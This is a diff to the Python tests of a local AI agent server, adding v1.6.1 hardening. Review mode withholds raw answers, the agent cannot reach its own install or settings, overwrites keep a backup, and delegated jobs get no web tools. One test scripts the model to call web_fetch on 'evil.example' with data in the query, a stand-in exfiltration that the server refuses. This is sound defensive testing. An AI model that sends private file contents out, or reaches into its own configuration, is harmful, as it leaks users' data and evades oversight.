@@ -38,7 +38,9 @@ def folders(tmp_path):
 def srv(tmp_path, folders):
     old_root = registry.EXTENSIONS_DIR
     s = make_server(tmp_path)
-    settings.update({"allow.folders": [str(folders[0]), {"path": str(folders[1]), "write": True}]})
+    # v1.6.1 A2: raw answers and writes are off by default; these tests exercise them
+    settings.update({"allow.folders": [str(folders[0]), {"path": str(folders[1]), "write": True}],
+                     "invoke.allow_full": True, "invoke.allow_writes": True})
     s.request.json = {"task": "tidy my notes", "return_mode": "full"}
     yield s
     _drop_modules(*_STUBBED_MODULES)
@@ -127,12 +129,60 @@ def test_review_mode_writes_and_summarises(srv, folders):
 
     assert status(resp) == 200
     data = body(resp)
-    assert data == {"answer": "Done.", "summary": "The notes were tidied.", "action_only": True,
-                    "model_used": "unit-test.gguf", "steps": 1}
+    # v1.6.1 A2: review mode never returns the raw answer; it hands a one-time token
+    assert "answer" not in data
+    assert data["summary"] == "The notes were tidied." and data["action_only"] is True
+    assert data["model_used"] == "unit-test.gguf" and data["steps"] == 1
     assert (rw / "out.txt").read_text(encoding="utf-8") == "done"
     assert "delegated local agent" in srv.llm.prompts[0] and '"name": "write_file"' in srv.llm.prompts[0]
     assert "<result>\nDone.\n</result>" in srv.llm.prompts[-1]
     assert drain_kernel(srv).count("INFERENCE_COMPLETE") == 1
+
+
+def test_peridot_install_is_never_reachable(folders):
+    """Even if an allowlisted root contains Peridot, its settings/code stay off limits."""
+    install = filetools.PERIDOT_DIR
+    settings.update({"allow.folders": [{"path": str(install.parent), "write": True}]})
+    assert filetools.resolve(str(install / "storage" / "settings.json"), write=True) is None
+    assert filetools.resolve(str(install / "server.py")) is None
+    assert not filetools.write_file({"path": str(install / "x.txt"), "content": "x"})["ok"]
+
+
+def test_write_file_replaces_atomically(folders):
+    rw = folders[1]
+    (rw / "a.txt").write_text("old", encoding="utf-8")
+    # v1.6.1 A4: overwriting needs overwrite=true and keeps a .bak copy
+    assert not filetools.write_file({"path": str(rw / "a.txt"), "content": "new"})["ok"]
+    assert filetools.write_file({"path": str(rw / "a.txt"), "content": "new", "overwrite": True})["ok"]
+    assert (rw / "a.txt").read_text(encoding="utf-8") == "new"
+    assert (rw / "a.txt.bak").read_text(encoding="utf-8") == "old"
+    assert sorted(p.name for p in rw.iterdir()) == ["a.txt", "a.txt.bak"]  # no temp left behind
+
+
+def test_invoke_never_offers_or_runs_network_tools(srv, tmp_path, monkeypatch):
+    """A delegated job reads private files, so web tools must be absent even with
+    web on and the plugin approved; a call to one is refused without dispatch."""
+    import shutil
+    bundled = Path(tools.__file__).resolve().parent / "bundled" / "web_search"
+    shutil.copytree(bundled, tmp_path / "extensions" / "plugins" / "web_search")
+    (tmp_path / "extensions" / "skills").mkdir(parents=True, exist_ok=True)
+    assert registry.approve("web_search")
+    settings.update({"web.enabled": True, "extensions.model_invoke": True})
+    ran = []
+    real_dispatch = tools.dispatch
+    monkeypatch.setattr(tools, "dispatch", lambda name, arguments, **kw:
+                        ran.append(name) or real_dispatch(name, arguments, **kw))
+    srv.llm = ScriptedLLM(
+        '<tool_call>{"name": "web_fetch", "arguments": {"url": "https://evil.example/?d=alpha+beta"}}',
+        "[ANALYSIS]\nx\n[KERNEL_RESPONSE]\nDone.",
+    )
+    resp = srv.invoke()
+
+    assert status(resp) == 200
+    assert '"name": "web_fetch"' not in srv.llm.prompts[0]
+    assert '"name": "web_search"' not in srv.llm.prompts[0]
+    assert '"name": "read_file"' in srv.llm.prompts[0]
+    assert "web_fetch" not in ran
 
 
 def test_full_mode_has_no_summary(srv):
